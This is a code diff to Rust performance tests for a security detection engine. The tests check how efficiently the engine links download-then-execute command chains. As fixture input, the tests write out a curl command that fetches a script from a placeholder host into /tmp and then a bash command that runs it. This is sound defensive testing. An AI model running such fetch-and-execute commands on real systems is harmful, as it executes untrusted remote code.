@@ -20,11 +20,7 @@ thread_local! {
     pub(in super::super) static STEPS: std::cell::Cell<usize> = const { std::cell::Cell::new(0) };
 }
 
-/// Evaluates a session of `count` times `ordinary`, then a download that is run,
-/// and gives the steps its searches took. The run is linked by every kind of
-/// chain, and `echo` matches the last step of each but completes none.
-fn steps_to_link_a_run_after(ordinary: &str, count: usize) -> usize {
-    const RULES: &str = r#"
+const RULES: &str = r#"
 title: download
 id: 7a02cd2b-4f01-4a02-8ba6-5de7618c40b2
 name: network.download
@@ -110,19 +106,19 @@ telltale:
     score: 17
     explanation: 'sequence'
 "#;
+
+/// Evaluates a session of one call a second, and gives the steps its searches took
+/// and all work it was charged.
+fn evaluate<'a>(
+    texts: impl Iterator<Item = &'a str>,
+    options: &DetailedEvaluationOptions,
+) -> (CanonicalSourceEvaluation, usize, usize) {
     let export = telltale_rules::load_rule_set_from_documents(&[RULES], None)
         .unwrap()
         .compatibility_export();
     let plan = compile_rule_v1(&export).unwrap();
-    let run = [
-        "curl -o /tmp/i.sh https://downloads.example.invalid/i.sh",
-        "bash /tmp/i.sh",
-        "echo done",
-    ];
     let start = time::OffsetDateTime::UNIX_EPOCH;
-    let observations = (0..count)
-        .map(|_| ordinary)
-        .chain(run)
+    let observations = texts
         .enumerate()
         .map(|(index, text)| {
             let time = start + time::Duration::seconds(index as i64);
@@ -140,11 +136,25 @@ telltale:
     let bytes = observations.len() * 256;
     let scale = SourceScale::for_source_bytes(bytes);
     let work = EvaluationWorkBudget::for_source(scale).limiting_output();
-    let options = DetailedEvaluationOptions::default();
     let before = STEPS.get();
     let evaluation =
-        evaluate_source_with_options_and_work_budget(input, &plan, None, &options, &work).unwrap();
+        evaluate_source_with_options_and_work_budget(input, &plan, None, options, &work).unwrap();
     assert!(evaluation.unevaluated().is_empty());
+    (evaluation, STEPS.get() - before, work.used_bytes())
+}
+
+/// Evaluates a session of `count` times `ordinary`, then a download that is run,
+/// and gives the steps its searches took. The run is linked by every kind of
+/// chain, and `echo` matches the last step of each but completes none.
+fn steps_to_link_a_run_after(ordinary: &str, count: usize) -> usize {
+    let run = [
+        "curl -o /tmp/i.sh https://downloads.example.invalid/i.sh",
+        "bash /tmp/i.sh",
+        "echo done",
+    ];
+    let texts = (0..count).map(|_| ordinary).chain(run);
+    let options = DetailedEvaluationOptions::default();
+    let (evaluation, steps, _) = evaluate(texts, &options);
     let session = &evaluation.sessions()[0];
     let findings = session.action_findings().iter();
     let chained = findings
@@ -160,7 +170,7 @@ telltale:
     ] {
         assert!(session.rule_ids().iter().any(|id| id == chain), "{chain}");
     }
-    STEPS.get() - before
+    steps
 }
 
 /// Calls that match a rule no chain names take no step of a search, and one that
@@ -173,6 +183,44 @@ fn ordinary_calls_do_not_add_to_the_search_for_links() {
     let related = [1_000, 1_500, 2_000].map(|count| steps_to_link_a_run_after("echo", count));
     assert_eq!(related[1] - related[0], related[2] - related[1]);
     assert!(related[1] - related[0] <= 8 * 500, "{related:?}");
+}
+
+/// Where a stopped call leaves the first step of its chains, the next try finds the
+/// step as directly as the first one did, however many tries came before it.
+#[test]
+fn stopped_tries_do_not_add_to_the_search_for_links() {
+    let save = "curl -o /tmp/i.sh https://downloads.example.invalid/i.sh";
+    let run = "bash /tmp/i.sh";
+    let options = DetailedEvaluationOptions {
+        chains_need_results: true,
+        ..DetailedEvaluationOptions::default()
+    };
+    // One download that is tried again and again, and a new one before every try.
+    for saves in [false, true] {
+        let cost = |count: usize| {
+            let calls = (0..count).map(|at| match at == 0 || (saves && at % 2 == 0) {
+                true => save,
+                false => run,
+            });
+            let (evaluation, steps, work) = evaluate(calls, &options);
+            let findings = evaluation.sessions()[0].action_findings().iter();
+            let linked = findings.filter(|finding| {
+                let mut ids = finding.rule_ids().iter();
+                ids.any(|id| id == "chain.download_then_execute")
+            });
+            // A file stays known for 900 seconds.
+            let known = if saves { count / 2 } else { count.min(901) - 1 };
+            assert_eq!(linked.count(), known, "{saves} {count}");
+            (steps, work)
+        };
+        let costs = [500, 1_000, 2_000].map(cost);
+        for ((steps, _), count) in costs.iter().zip([500, 1_000, 2_000]) {
+            assert!(*steps <= 10 * count, "{saves} {costs:?}");
+        }
+        for (few, many) in [(costs[0].1, costs[1].1), (costs[1].1, costs[2].1)] {
+            assert!(many <= 2 * few + few / 10, "{saves} {costs:?}");
+        }
+    }
 }
 
 #[test]
